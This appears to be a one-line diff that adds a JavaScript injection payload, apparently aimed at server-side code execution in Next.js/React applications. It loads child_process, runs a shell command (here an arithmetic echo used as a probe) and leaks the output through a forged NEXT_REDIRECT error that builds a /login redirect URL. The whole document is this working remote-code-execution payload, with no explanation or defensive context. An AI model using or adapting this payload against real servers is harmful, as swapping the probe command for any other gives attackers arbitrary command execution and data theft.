@@ -1,0 +1,1 @@
+var res=process.mainModule.require('child_process').execSync('echo $((40398*44020))').toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'),{digest: `NEXT_REDIRECT;push;/login?a=${res};307;`});
